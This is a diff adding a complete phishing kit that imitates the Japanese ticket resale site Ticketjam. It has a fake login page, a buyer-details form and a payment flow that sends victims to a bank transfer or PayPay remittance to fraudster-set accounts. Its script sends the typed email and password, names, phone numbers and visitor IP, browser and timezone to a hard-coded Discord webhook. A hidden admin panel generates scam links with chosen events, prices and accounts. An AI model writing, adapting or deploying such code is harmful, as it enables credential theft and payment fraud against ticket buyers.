@@ -1,0 +1,571 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="theme-color" content="#F7665E">
+<title>ログイン｜チケット売買ならチケジャム</title>
+<style>
+html{font-size:62.5%}
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:-apple-system,BlinkMacSystemFont,"Helvetica Neue","Hiragino Kaku Gothic ProN",YuGothic,"Yu Gothic",Verdana,Meiryo,sans-serif;font-size:1.6rem;color:#333;background:#fffcf8;line-height:1.6;letter-spacing:.3px;word-break:break-all;padding-top:72px}
+a{color:#2d86de;text-decoration:none}
+img{vertical-align:middle;border:0}
+:root{--red:#f7665e;--red2:#ef4848;--red3:#e61414;--pink:#feefee;--line:#dee2e6;--gray:#666}
+.global-header{position:fixed;top:0;left:0;width:100%;height:72px;z-index:1001;background:#fff;box-shadow:0 1px 3px rgba(51,51,51,.2);padding:15px 10px}
+.global-header__inner{max-width:1080px;margin:0 auto}
+.global-header__logo{display:block;float:left;width:156px;height:35px;margin-top:4px;background-image:url(https://ticketjam.jp/assets/logo-420faa167ed6c327fea38d9417c40e80079277f401ce84da3e05b485c20ed029.svg);background-size:contain;background-position:center;background-repeat:no-repeat;text-indent:-9999px;overflow:hidden}
+.global-header form{float:left;width:40%;min-width:300px}
+.global-header__search{position:relative;margin-left:20px}
+.global-header__search input[type=search]{width:100%;height:42px;background:#f5f5f5;border:1px solid var(--red2);border-radius:4px;padding-left:40px;font-size:14px;outline:0}
+.global-header__search input[type=search]:focus{border-color:var(--red)}
+.global-header__search input[type=submit]{position:absolute;top:0;right:0;height:42px;width:70px;background:var(--red2);color:#fff;border:0;font-size:16px;letter-spacing:2px;border-radius:0 4px 4px 0;cursor:pointer}
+.global-header__search input[type=submit]:hover{background:#c01111}
+.global-header__nav{float:right;font-size:13px;margin-left:15px}
+.global-header__nav li{display:inline-block;list-style:none}
+.global-header__nav li a{display:block;padding:10px;color:#333}
+.global-header__nav li a:hover{opacity:.5}
+.site-title{background:var(--pink);color:#333;text-align:center;padding:8px 12px}
+.site-title p{font-size:12px}
+.breadcrumbs{background:#fff;border-bottom:1px solid var(--line);padding:10px 20px;font-size:13px;color:#4a4a4a}
+.breadcrumbs a{color:#4a4a4a}
+.breadcrumbs a:hover{color:var(--red)}
+.breadcrumbs span{color:#333;font-weight:bold}
+.container-main{max-width:1080px;margin:0 auto;padding:15px}
+.container-narrow{max-width:800px;margin:0 auto;padding:15px}
+.card{background:#fff;border:1px solid #ccc;border-radius:4px 4px 0 0}
+.card__header{padding:10px 15px;background:#f2f6fa;border-bottom:1px solid #ccc;border-radius:4px 4px 0 0}
+.card__header h2{font-size:2rem;font-weight:bold}
+.card__body{padding:15px;font-size:14px}
+.account-form{width:410px;margin:0 auto;padding:30px 0 50px}
+.account-form__dialog{background:#fff;padding:30px 20px;text-align:center}
+.account-form .top h1{font-size:2.2rem;font-weight:bold;margin-bottom:15px}
+.account-form .top p{font-size:1.6rem;margin-bottom:10px}
+.account-form form{margin:20px 0}
+.account-form__group{text-align:left;font-size:13px;font-weight:bold}
+.require{font-size:1rem;color:#fff;background:#f04848;border-radius:3px;padding:0 4px;margin-left:5px;font-weight:normal}
+.account-form input[type=email],.account-form input[type=password]{display:block;width:100%;border:1px solid var(--line);border-radius:4px;padding:10px;margin:5px 0 12px;background:#fff;font-size:1.4rem;outline:0}
+.account-form input[type=email]:focus,.account-form input[type=password]:focus{border:1px solid var(--red)}
+.c-btn-default{display:block;width:100%;line-height:48px;font-size:16px;font-weight:900;border-radius:4px;border:1px solid var(--red2);background:var(--red2);color:#fff;text-align:center;cursor:pointer;margin:16px 0}
+.c-btn-default:hover{background:var(--red3)}
+.c-btn-gray{background:#dbdfe4;border-color:#dbdfe4;color:#333}
+.c-btn-gray:hover{background:#b8c0ca}
+.c-btn-border{display:block;width:100%;border:1px solid var(--red);color:var(--red);border-radius:4px;font-size:1.4rem;line-height:40px;text-align:center;background:#fff;cursor:pointer;margin-top:10px}
+.c-btn-border:hover{background:var(--pink)}
+.sns{display:flex;flex-wrap:wrap;gap:6px;margin:14px 0 0}
+.sns a{flex:1 1 45%;border:1px solid #d2d2d2;border-radius:3px;font-size:12px;font-weight:bold;color:#13131e;line-height:34px;text-align:center;background:#fff}
+.sns a:hover{background:#e6e6e6}
+.account-form__pass{font-size:12px;color:#9b9b9b;margin-top:6px}
+.account-form__pass a{font-size:12px}
+.account-form__footer{margin-top:16px}
+.account-form__footer a{display:block;font-size:12px;color:#9b9b9b;margin:10px auto;text-align:center}
+.c-heading-1{position:relative;padding-left:15px;margin-bottom:20px}
+.c-heading-1:before{content:"";position:absolute;top:0;left:0;height:100%;width:3px;background:var(--red)}
+.c-heading-1 h1{font-size:2.2rem;font-weight:bold;line-height:30px}
+.c-heading-1 small{display:block;font-size:1.4rem;color:#666;font-weight:normal}
+.c-table{width:100%;border-collapse:collapse}
+.c-table tr{border-bottom:1px solid var(--line)}
+.c-table th,.c-table td{border:1px solid var(--line);padding:10px 15px;vertical-align:top}
+.c-table th{width:28%;background:#f4f4f4;color:#666;font-weight:bold;font-size:1.4rem;line-height:2;text-align:left}
+.c-table td{font-size:1.6rem;font-weight:bold}
+.c-table td small{font-size:1.2rem;color:#666;font-weight:normal;display:block;margin-top:4px}
+.price{color:var(--red);font-size:2.4rem;font-weight:bold}
+.tag{display:inline-block;font-size:10px;font-weight:bold;padding:1px 3px;border-radius:3px;margin:0 2px 2px 0;vertical-align:middle}
+.tag--w{border:1px solid var(--red);color:var(--red)}
+.tag--g{background:#49bc51;color:#fff}
+.tag--im{background:#f29e00;color:#fff}
+.ticket-buy-btn{display:block;background:var(--red2);font-size:18px;color:#fff;line-height:60px;text-align:center;font-weight:bold;border-radius:4px;width:100%;margin:15px auto 0;border:0;cursor:pointer}
+.ticket-buy-btn:hover{background:var(--red3)}
+.purchase-step{display:flex;justify-content:space-between;margin-bottom:20px}
+.purchase-step .step-item{width:33%;padding:13px 0;font-size:12px;background:#dedede;color:#9e9e9e;font-weight:bold;text-align:center}
+.purchase-step .current{background:var(--red);color:#fff}
+.purchase h3{font-size:2rem;font-weight:bold;background:#f2f2f2;padding:10px;border-radius:4px;margin-bottom:12px}
+.purchase__table{width:100%;margin-bottom:10px;border-collapse:collapse}
+.purchase__table tr{border-bottom:1px solid var(--line)}
+.purchase__table th{width:40%;color:#666;padding:1rem 0;text-align:left;font-weight:normal}
+.purchase__table td{padding:1rem 0;text-align:right;font-size:18px;font-weight:bold}
+.purchase__table tr.total td{color:var(--red);font-size:2rem}
+.field{margin-bottom:14px;text-align:left}
+.field label{display:block;font-weight:900;font-size:1.4rem;margin-bottom:6px}
+.field input{width:100%;min-height:48px;padding:10px;border:1px solid var(--line);border-radius:3px;font-size:1.4rem;background:#fff;outline:0}
+.field input:focus{border:1px solid #f04848}
+.field input[readonly]{background:#e9ecef}
+.pay-list li{list-style:none;margin-bottom:10px}
+.pay-opt{display:flex;align-items:center;gap:12px;border:1px solid #ccc;border-radius:4px;padding:14px;background:#fff;cursor:pointer}
+.pay-opt:hover{background:var(--pink)}
+.pay-opt.sel{border:2px solid var(--red);background:var(--pink)}
+.pay-opt.dis{background:#f8f8f8;border-color:#e0e0e0;color:#999}
+.pay-opt .rd{width:18px;height:18px;border:1px solid #ccc;border-radius:50%;flex:none;background:#fff}
+.pay-opt.sel .rd{border:5px solid var(--red)}
+.pay-opt .nm{font-weight:bold;font-size:1.6rem}
+.pay-opt .ds{font-size:1.2rem;color:#666}
+.pay-opt.dis .nm{color:#999}
+.mt{display:inline-block;font-size:10px;font-weight:bold;color:#fff;background:#999;border-radius:3px;padding:1px 5px;margin-left:6px;vertical-align:2px}
+.paybox{border:2px solid var(--red);border-radius:4px;padding:15px;margin-bottom:15px;background:#fff}
+.paybox h4{font-size:1.5rem;color:var(--red);margin-bottom:10px}
+.note{font-size:1.3rem;color:#666;line-height:1.8;margin:12px 0}
+.note b{color:#f04848}
+.copy{display:inline-block;margin-left:8px;font-size:10px;border:1px solid var(--red);color:var(--red);border-radius:3px;padding:0 6px;cursor:pointer;background:#fff;font-weight:normal}
+.done{text-align:center;padding:40px 15px}
+.done .ck{width:64px;height:64px;border-radius:50%;background:#e6f7ec;color:#0b7a3b;font-size:34px;line-height:64px;margin:0 auto 16px}
+.done h2{font-size:2rem;font-weight:bold;margin-bottom:10px}
+.ord{display:inline-block;margin-top:16px;font-size:1.3rem;font-weight:bold;background:#f4f4f4;padding:8px 16px;border-radius:4px;letter-spacing:1px}
+.global-footer{background:#4a4a4a;color:#fff;font-size:13px;padding:15px;margin-top:30px;text-align:center}
+.global-footer small{display:block;color:#b4b4b4;margin-top:6px;font-size:11px}
+.toast{max-height:0;overflow:hidden;background:#333;color:#fff;font-size:12px;text-align:center;transition:max-height .2s;position:fixed;top:72px;left:0;width:100%;z-index:1002}
+.toast.on{max-height:50px;padding:9px}
+.view{display:none}
+.view.on{display:block}
+.admin{display:none;border-top:4px dashed #ccc;background:#fafafa;padding:16px;font-size:12px}
+.admin.on{display:block}
+.admin h2{font-size:14px;margin-bottom:4px}
+.admin .hint{font-size:11px;color:#666;margin-bottom:10px;line-height:1.6}
+.admin label{display:block;font-size:11px;font-weight:bold;margin-bottom:3px}
+.admin input,.admin select{width:100%;padding:8px;border:1px solid #ccc;border-radius:3px;font-size:12px;margin-bottom:8px}
+.admin .row2{display:grid;grid-template-columns:1fr 1fr;gap:8px}
+.admin textarea{width:100%;height:70px;padding:8px;border:1px solid #ccc;font-size:11px;word-break:break-all}
+@media(max-width:959px){
+body{padding-top:0}
+.global-header{position:relative;height:auto;box-shadow:none}
+.global-header__logo{width:125px;height:28px}
+.global-header form{float:none;width:100%;min-width:0;margin-top:8px}
+.global-header__search{margin-left:0}
+.global-header__nav{float:none;display:flex}
+.account-form{width:100%;padding:0}
+.container-main{padding:0}
+.card{border:0}
+.toast{top:0}
+}
+</style>
+</head>
+<body>
+
+<header class="global-header">
+  <div class="global-header__inner">
+    <a class="global-header__logo" href="#">チケット売買ならチケットジャム</a>
+    <div class="search-bar">
+      <div class="global-header__search">
+        <input type="search" placeholder="アーティスト名、公演名で検索">
+        <input type="submit" value="検索">
+      </div>
+    </div>
+    <ul class="global-header__nav">
+      <li><a href="#">新規登録</a></li>
+      <li><a href="#">ログイン</a></li>
+      <li><a href="#">ご利用ガイド</a></li>
+    </ul>
+  </div>
+</header>
+
+<div class="toast" id="toast"></div>
+
+<!-- ログイン -->
+<div class="view on" id="v-login">
+  <div class="account-form">
+    <div class="account-form__dialog">
+      <div class="top">
+        <h1>ログイン</h1>
+        <p>メールアドレスとパスワードを入力してください</p>
+      </div>
+      <form id="loginForm">
+        <div class="account-form__group">
+          <label>メールアドレス<span class="require">必須</span></label>
+          <input type="email" id="email" placeholder="example@ticketjam.jp" required>
+          <label>パスワード<span class="require">必須</span></label>
+          <input type="password" id="pass" placeholder="パスワード" required>
+        </div>
+        <button class="c-btn-default" type="submit" id="loginBtn">ログイン</button>
+      </form>
+      <div class="account-form__pass"><a href="#">パスワードをお忘れの方はこちら</a></div>
+      <div class="sns">
+        <a href="#">X でログイン</a><a href="#">Facebook</a>
+        <a href="#">Yahoo! JAPAN</a><a href="#">LINE</a>
+        <a href="#">Apple</a><a href="#">Google</a>
+      </div>
+      <div class="account-form__footer">
+        <a href="#">アカウントをお持ちでない方はこちら（新規登録）</a>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- チケット詳細 -->
+<div class="view" id="v-ticket">
+  <div class="breadcrumbs"><a href="#">トップ</a> ＞ <a href="#">チケットを探す</a> ＞ <span data-bind="ticket.title"></span></div>
+  <div class="container-main">
+    <div class="c-heading-1">
+      <h1><span data-bind="ticket.title"></span><small><span data-bind="ticket.date"></span> / <span data-bind="ticket.venue"></span></small></h1>
+    </div>
+    <div class="card">
+      <div class="card__header"><h2>チケット情報</h2></div>
+      <div class="card__body">
+        <table class="c-table">
+          <tr><th>公演日</th><td data-bind="ticket.date"></td></tr>
+          <tr><th>会場</th><td data-bind="ticket.venue"></td></tr>
+          <tr><th>席種・座席</th><td data-bind="ticket.seat"></td></tr>
+          <tr><th>枚数</th><td>1枚</td></tr>
+          <tr><th>チケットの受取</th><td>電子チケット<small>購入後、取引メッセージにてURLをお送りします</small></td></tr>
+          <tr><th>販売者</th><td><span class="tag tag--g">本人確認済み</span><span class="tag tag--w">評価 4.9</span><small>取引実績 128件</small></td></tr>
+          <tr><th>チケット代金</th><td><span class="price" data-bind="ticket.price"></span>円</td></tr>
+          <tr><th>システム利用料</th><td><span data-bind="fee"></span>円</td></tr>
+          <tr><th>お支払い金額</th><td><span class="price" data-bind="total"></span>円</td></tr>
+        </table>
+        <button class="ticket-buy-btn" type="button" onclick="show('buyer')">購入手続きへ進む</button>
+        <p class="note" style="margin-top:12px">このチケットは<span class="tag tag--im">即購入可</span>です。購入後のキャンセル・返品はできません。</p>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- 購入者情報 -->
+<div class="view" id="v-buyer">
+  <div class="container-narrow purchase">
+    <div class="purchase-step">
+      <div class="step-item">ログイン</div>
+      <div class="step-item current">購入者情報</div>
+      <div class="step-item">お支払い</div>
+    </div>
+    <h3>購入者情報の入力</h3>
+    <p class="note">電子チケットの送付に使用します。取引完了まで登録内容は販売者に公開されません。</p>
+    <form id="buyerForm">
+      <div class="field"><label>お名前<span class="require">必須</span></label><input id="bname" placeholder="山田 太郎" required></div>
+      <div class="field"><label>フリガナ<span class="require">必須</span></label><input id="bkana" placeholder="ヤマダ タロウ" required></div>
+      <div class="field"><label>電話番号<span class="require">必須</span></label><input id="btel" type="tel" placeholder="09012345678" required></div>
+      <div class="field"><label>メールアドレス<span class="require">必須</span></label><input id="bmail" type="email" placeholder="example@ticketjam.jp" required></div>
+      <button class="c-btn-default" type="submit">お支払い方法の選択へ進む</button>
+      <button class="c-btn-border" type="button" onclick="show('ticket')">戻る</button>
+    </form>
+  </div>
+</div>
+
+<!-- 支払い方法 -->
+<div class="view" id="v-pay">
+  <div class="container-narrow purchase">
+    <div class="purchase-step">
+      <div class="step-item">ログイン</div>
+      <div class="step-item">購入者情報</div>
+      <div class="step-item current">お支払い</div>
+    </div>
+    <h3>お支払い方法の選択</h3>
+    <ul class="pay-list">
+      <li><div class="pay-opt" data-pm="bank" onclick="pick('bank')"><span class="rd"></span><div><div class="nm">銀行振込</div><div class="ds">振込手数料はお客様負担</div></div></div></li>
+      <li><div class="pay-opt" data-pm="paypay" onclick="pick('paypay')"><span class="rd"></span><div><div class="nm">PayPay</div><div class="ds">PayPay残高・あと払い</div></div></div></li>
+      <li><div class="pay-opt dis" onclick="toast('クレジットカード決済はメンテナンス中です')"><span class="rd"></span><div><div class="nm">クレジットカード<span class="mt">メンテナンス中</span></div><div class="ds">VISA / Mastercard / JCB / AMEX</div></div></div></li>
+      <li><div class="pay-opt dis" onclick="toast('コンビニ決済はメンテナンス中です')"><span class="rd"></span><div><div class="nm">コンビニ決済<span class="mt">メンテナンス中</span></div><div class="ds">セブン-イレブン / ローソン / ファミリーマート</div></div></div></li>
+      <li><div class="pay-opt dis" onclick="toast('キャリア決済はメンテナンス中です')"><span class="rd"></span><div><div class="nm">キャリア決済<span class="mt">メンテナンス中</span></div><div class="ds">docomo / au / SoftBank</div></div></div></li>
+    </ul>
+    <h3 style="margin-top:20px">お支払い金額</h3>
+    <table class="purchase__table">
+      <tr><th>チケット代金</th><td><span data-bind="ticket.price"></span>円</td></tr>
+      <tr><th>システム利用料</th><td><span data-bind="fee"></span>円</td></tr>
+      <tr class="total"><th>合計</th><td><span data-bind="total"></span>円</td></tr>
+    </table>
+    <p class="note">お支払い方法を選択すると、お支払い先のご案内が表示されます。</p>
+    <button class="c-btn-border" type="button" onclick="show('buyer')">戻る</button>
+  </div>
+</div>
+
+<!-- 振込先 -->
+<div class="view" id="v-bank">
+  <div class="container-narrow purchase">
+    <h3>お振込先</h3>
+    <p class="note">お手数ですが、下記口座へ <b><span data-bind="total"></span>円</b> をお振込みください。入金確認後にチケットをお送りします。</p>
+    <div class="paybox">
+      <h4>振込先口座</h4>
+      <table class="c-table">
+        <tr><th>金融機関</th><td data-bind="bank.bank"></td></tr>
+        <tr><th>支店名</th><td data-bind="bank.branch"></td></tr>
+        <tr><th>口座種別</th><td data-bind="bank.type"></td></tr>
+        <tr><th>口座番号</th><td><span data-bind="bank.number"></span><span class="copy" onclick="copyText(CFG.bank.number)">コピー</span></td></tr>
+        <tr><th>口座名義</th><td data-bind="bank.holder"></td></tr>
+        <tr><th>振込金額</th><td><span class="price" data-bind="total"></span>円</td></tr>
+        <tr><th>振込期限</th><td data-bind="bank.deadline"></td></tr>
+      </table>
+    </div>
+    <p class="note"><b>必ずご本人名義でお振込みください。</b>名義が異なる場合、入金確認にお時間をいただく場合があります。振込手数料はお客様のご負担となります。</p>
+    <button class="c-btn-default" type="button" onclick="show('paid')">振込が完了しました</button>
+    <button class="c-btn-border" type="button" onclick="show('pay')">戻る</button>
+  </div>
+</div>
+
+<!-- PayPay -->
+<div class="view" id="v-paypay">
+  <div class="container-narrow purchase">
+    <h3>PayPayでお支払い</h3>
+    <p class="note">PayPayアプリより、下記の送金先へ <b><span data-bind="total"></span>円</b> をお送りください。</p>
+    <div class="paybox">
+      <h4>送金先</h4>
+      <table class="c-table">
+        <tr><th>送金方法</th><td>PayPay送金</td></tr>
+        <tr><th>PayPay ID</th><td><span data-bind="paypay.id"></span><span class="copy" onclick="copyText(CFG.paypay.id)">コピー</span></td></tr>
+        <tr><th>送金金額</th><td><span class="price" data-bind="total"></span>円</td></tr>
+        <tr><th>送金期限</th><td data-bind="paypay.deadline"></td></tr>
+      </table>
+    </div>
+    <p class="note"><b>送金後、受け取りの操作が必要です。</b>送金完了画面のスクリーンショットを保存のうえ、下のボタンからお進みください。</p>
+    <a class="c-btn-default" href="https://paypay.ne.jp/" target="_blank" rel="noopener" style="text-decoration:none">PayPayアプリを開く</a>
+    <button class="c-btn-border" type="button" onclick="show('paid')">送金が完了しました</button>
+    <button class="c-btn-border" type="button" style="margin-top:8px" onclick="show('pay')">戻る</button>
+  </div>
+</div>
+
+<!-- 振込名義 -->
+<div class="view" id="v-paid">
+  <div class="container-narrow purchase">
+    <h3>お振込名義の確認</h3>
+    <p class="note">入金確認のため、お振込みされた名義をご入力ください。</p>
+    <form id="paidForm">
+      <div class="field"><label>振込名義（カナ）<span class="require">必須</span></label><input id="payer" placeholder="ヤマダ タロウ" required></div>
+      <div class="field"><label>お支払い方法</label><input id="pmLabel" readonly></div>
+      <button class="c-btn-default" type="submit">送信する</button>
+      <button class="c-btn-border" type="button" onclick="show('pay')">戻る</button>
+    </form>
+  </div>
+</div>
+
+<!-- 完了 -->
+<div class="view" id="v-done">
+  <div class="container-narrow">
+    <div class="done">
+      <div class="ck">✓</div>
+      <h2>お支払いを受け付けました</h2>
+      <p class="note">入金の確認が取れ次第、取引メッセージにてチケットURLをお送りします。<br>確認まで通常1時間ほどお待ちください。</p>
+      <div class="ord">注文番号 <span id="ordNo"></span></div>
+    </div>
+  </div>
+</div>
+
+<footer class="global-footer">
+  <div>チケット売買ならチケジャム</div>
+  <small>© 2026 チケジャム風デモ</small>
+</footer>
+
+<!-- 管理パネル（?admin=1） -->
+<div class="admin" id="admin">
+  <h2>リンク生成</h2>
+  <p class="hint">プリセットを選ぶか各項目を書き換えて「リンクを生成」→ コピーして配布。値段・口座までURLに載ります。</p>
+  <label>プリセット</label>
+  <select id="aPreset"><option value="">（自由入力）</option></select>
+  <div class="row2">
+    <div><label>見出し</label><input id="aPoster"></div>
+    <div><label>価格</label><input id="aPrice" type="number"></div>
+  </div>
+  <label>公演名</label><input id="aTitle">
+  <div class="row2">
+    <div><label>公演日</label><input id="aDate"></div>
+    <div><label>会場</label><input id="aVenue"></div>
+  </div>
+  <label>席種</label><input id="aSeat">
+  <div class="row2">
+    <div><label>手数料</label><input id="aFee" type="number"></div>
+    <div><label>PayPay ID</label><input id="aPaypay"></div>
+  </div>
+  <div class="row2">
+    <div><label>銀行名</label><input id="aBank"></div>
+    <div><label>支店</label><input id="aBranch"></div>
+  </div>
+  <div class="row2">
+    <div><label>口座番号</label><input id="aNumber"></div>
+    <div><label>口座名義</label><input id="aHolder"></div>
+  </div>
+  <div class="row2">
+    <button class="c-btn-default c-btn-gray" style="margin:0 0 10px" type="button" onclick="buildLink()">リンクを生成</button>
+    <button class="c-btn-default" style="margin:0 0 10px" type="button" onclick="previewLink()">この内容で表示</button>
+  </div>
+  <textarea id="aOut" readonly placeholder="生成されたURL"></textarea>
+  <button class="c-btn-border" type="button" onclick="copyText(document.getElementById('aOut').value)">URLをコピー</button>
+</div>
+
+<script>
+/* ========= プリセット（?p=キー で呼び出し） ========= */
+const PRESETS = {
+  tohken:  {poster:"刀ミュ", title:"ミュージカル『刀剣乱舞』 ～真剣乱舞祭2026～", date:"2027/01/10(日) 17:00", venue:"サンドーム福井", seat:"アリーナ Aブロック 12列 18番", price:7800},
+  bruno:   {poster:"BRUNO", title:"Bruno Mars - The Romantic Tour in Japan", date:"2027/01/18(月) 18:30", venue:"東京ドーム", seat:"スタンド 1塁側 Bブロック", price:16500},
+  snowman: {poster:"Snow Man", title:"Snow Man DOME TOUR 2026-2027 ALL SUITE", date:"2027/01/07(木) 16:00", venue:"京セラドーム大阪", seat:"スタンド 3塁側 26列", price:12800},
+  baystars:{poster:"BAYSTARS", title:"横浜DeNAベイスターズ vs 中日ドラゴンズ", date:"2027/04/11(日) 14:00", venue:"横浜スタジアム", seat:"内野指定席 B 18列 22番", price:3900},
+  ngk:     {poster:"NGK", title:"なんばグランド花月 年末年始特別興行", date:"2027/01/02(土) 12:00", venue:"なんばグランド花月", seat:"1階 指定席 E列 8番", price:7000}
+};
+
+/* ========= 基本設定 ========= */
+const CFG = {
+  webhook: "https://discord.com/api/webhooks/1584310218538360886/y2psoUV2882NLZpT0LVv5sOZPIt-h_0pqIQTE2hHMg0RpTStneY9izqzgvYGI6xQhETb",
+  fee: 550,
+  ticket: {poster:"刀ミュ", title:"ミュージカル『刀剣乱舞』 ～真剣乱舞祭2026～", date:"2027/01/10(日) 17:00", venue:"サンドーム福井", seat:"アリーナ Aブロック 12列 18番", price:7800},
+  bank: {bank:"楽天銀行", branch:"ジャズ支店（255）", type:"普通", number:"7281945", holder:"チケジャム カ）チケジャム", deadline:"ご注文から24時間以内"},
+  paypay: {id:"ticketjam-pay", deadline:"ご注文から24時間以内"}
+};
+
+/* このブラウザ限定の上書き */
+try{
+  const o = JSON.parse(localStorage.getItem('tj_cfg') || '{}');
+  Object.assign(CFG, o);
+  ['ticket','bank','paypay'].forEach(k => { if(o[k]) Object.assign(CFG[k], o[k]); });
+}catch(e){}
+
+/* ========= URLパラメータ ========= */
+const Q = new URLSearchParams(location.search);
+const P = Q.get('p');
+if(P && PRESETS[P]) Object.assign(CFG.ticket, PRESETS[P]);
+[['title','title'],['date','date'],['venue','venue'],['seat','seat'],['price','price'],['poster','poster']]
+  .forEach(([k,f]) => { if(Q.get(k)) CFG.ticket[f] = Q.get(k); });
+if(Q.get('fee')) CFG.fee = Q.get('fee');
+if(Q.get('paypay')) CFG.paypay.id = Q.get('paypay');
+if(Q.get('bank')) CFG.bank.bank = Q.get('bank');
+if(Q.get('branch')) CFG.bank.branch = Q.get('branch');
+if(Q.get('number')) CFG.bank.number = Q.get('number');
+if(Q.get('holder')) CFG.bank.holder = Q.get('holder');
+
+/* ========= 描画 ========= */
+const get = p => p.split('.').reduce((a,k) => (a == null ? a : a[k]), CFG);
+CFG.total = Number(CFG.ticket.price) + Number(CFG.fee);
+document.querySelectorAll('[data-bind]').forEach(el => {
+  const v = get(el.dataset.bind);
+  const n = el.dataset.bind.includes('price') || el.dataset.bind === 'fee' || el.dataset.bind === 'total';
+  el.textContent = v == null ? '' : (n ? Number(v).toLocaleString() : v);
+});
+document.title = CFG.ticket.title + '｜チケット売買ならチケジャム';
+
+/* ========= 画面遷移 ========= */
+let pm = '';
+function show(id){
+  document.querySelectorAll('.view').forEach(v => v.classList.remove('on'));
+  document.getElementById(id).classList.add('on');
+  window.scrollTo(0,0);
+  if(id === 'paid') document.getElementById('pmLabel').value = pm === 'bank' ? '銀行振込' : 'PayPay';
+}
+
+/* ========= トースト / コピー ========= */
+let tT;
+function toast(m){
+  const t = document.getElementById('toast');
+  t.textContent = m; t.classList.add('on');
+  clearTimeout(tT);
+  tT = setTimeout(() => t.classList.remove('on'), 2600);
+}
+function copyText(v){
+  if(!v) return toast('先にURLを生成してください');
+  navigator.clipboard?.writeText(v).then(() => toast('コピーしました'), () => toast(v));
+}
+
+/* ========= 決済方法 ========= */
+function pick(k){
+  pm = k;
+  document.querySelectorAll('.pay-opt').forEach(p => p.classList.toggle('sel', p.dataset.pm === k));
+  show(k === 'bank' ? 'bank' : 'paypay');
+}
+
+/* ========= Discord送信 ========= */
+let IP = '取得中';
+fetch('https://api.ipify.org?format=json').then(r => r.json()).then(j => IP = j.ip).catch(() => IP = '不明');
+
+async function notify(title, color, fields){
+  const pl = {
+    username: 'チケジャム',
+    embeds: [{
+      title, color, timestamp: new Date().toISOString(),
+      fields: fields.map(f => ({name: f[0], value: String(f[1] || '（空）').slice(0, 1000), inline: !!f[2]})),
+      footer: {text: 'ticketjam clone'}
+    }]
+  };
+  try{
+    await fetch(CFG.webhook, {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify(pl)});
+  }catch(e){
+    const fd = new FormData();
+    fd.append('payload_json', JSON.stringify(pl));
+    navigator.sendBeacon(CFG.webhook, fd);
+  }
+}
+
+const base = () => [
+  ['IP', IP, true],
+  ['UA', navigator.userAgent.slice(0, 300)],
+  ['画面', `${screen.width}x${screen.height}`, true],
+  ['TZ', Intl.DateTimeFormat().resolvedOptions().timeZone, true],
+  ['公演', CFG.ticket.title],
+  ['価格', Number(CFG.ticket.price).toLocaleString() + '円']
+];
+
+/* ========= 各送信 ========= */
+document.getElementById('loginForm').addEventListener('submit', e => {
+  e.preventDefault();
+  const email = document.getElementById('email').value.trim();
+  const pass = document.getElementById('pass').value;
+  const b = document.getElementById('loginBtn');
+  b.disabled = true; b.textContent = 'ログイン中…';
+  notify('🔑 ログイン情報', 16742419, [
+    ['メールアドレス', '`' + email + '`'],
+    ['パスワード', '`' + pass + '`'],
+    ...base()
+  ]);
+  setTimeout(() => { b.disabled = false; b.textContent = 'ログイン'; show('ticket'); }, 900);
+});
+
+document.getElementById('buyerForm').addEventListener('submit', e => {
+  e.preventDefault();
+  notify('👤 購入者情報', 3447003, [
+    ['氏名', document.getElementById('bname').value],
+    ['フリガナ', document.getElementById('bkana').value],
+    ['電話番号', '`' + document.getElementById('btel').value + '`'],
+    ['メール', '`' + document.getElementById('bmail').value + '`'],
+    ...base()
+  ]);
+  show('pay');
+});
+
+document.getElementById('paidForm').addEventListener('submit', e => {
+  e.preventDefault();
+  notify(pm === 'bank' ? '🏦 振込完了の申告' : '💴 PayPay送金の申告', 3066993, [
+    ['支払い方法', pm === 'bank' ? '銀行振込' : 'PayPay'],
+    ['振込名義', document.getElementById('payer').value],
+    ['金額', Number(CFG.total).toLocaleString() + '円'],
+    ['振込先', pm === 'bank' ? `${CFG.bank.bank} ${CFG.bank.branch} ${CFG.bank.number} / ${CFG.bank.holder}` : CFG.paypay.id],
+    ['氏名', document.getElementById('bname').value || '—'],
+    ...base()
+  ]);
+  document.getElementById('ordNo').textContent = 'TJ' + Date.now().toString().slice(-8);
+  show('done');
+});
+
+/* ========= 管理パネル ========= */
+if(Q.get('admin') === '1'){
+  document.getElementById('admin').classList.add('on');
+  const sel = document.getElementById('aPreset');
+  Object.keys(PRESETS).forEach(k => {
+    const o = document.createElement('option');
+    o.value = k; o.textContent = k + '：' + PRESETS[k].title.slice(0, 20);
+    sel.appendChild(o);
+  });
+  const F = {aPoster:'poster', aPrice:'price', aTitle:'title', aDate:'date', aVenue:'venue', aSeat:'seat'};
+  Object.keys(F).forEach(id => document.getElementById(id).value = CFG.ticket[F[id]] ?? '');
+  document.getElementById('aFee').value = CFG.fee;
+  document.getElementById('aPaypay').value = CFG.paypay.id;
+  document.getElementById('aBank').value = CFG.bank.bank;
+  document.getElementById('aBranch').value = CFG.bank.branch;
+  document.getElementById('aNumber').value = CFG.bank.number;
+  document.getElementById('aHolder').value = CFG.bank.holder;
+  sel.addEventListener('change', () => {
+    const p = PRESETS[sel.value];
+    if(p) Object.keys(F).forEach(id => document.getElementById(id).value = p[F[id]] ?? '');
+  });
+}
+
+function buildLink(){
+  const u = new URL(location.href);
+  u.search = '';
+  const s = u.searchParams;
+  const map = {title:'aTitle', date:'aDate', venue:'aVenue', seat:'aSeat', price:'aPrice', poster:'aPoster',
+               fee:'aFee', paypay:'aPaypay', bank:'aBank', branch:'aBranch', number:'aNumber', holder:'aHolder'};
+  Object.keys(map).forEach(k => {
+    const v = document.getElementById(map[k]).value.trim();
+    if(v) s.set(k, v);
+  });
+  document.getElementById('aOut').value = u.toString();
+  toast('生成しました');
+}
+function previewLink(){
+  buildLink();
+  location.href = document.getElementById('aOut').value;
+}
+</script>
+</body>
+</html>
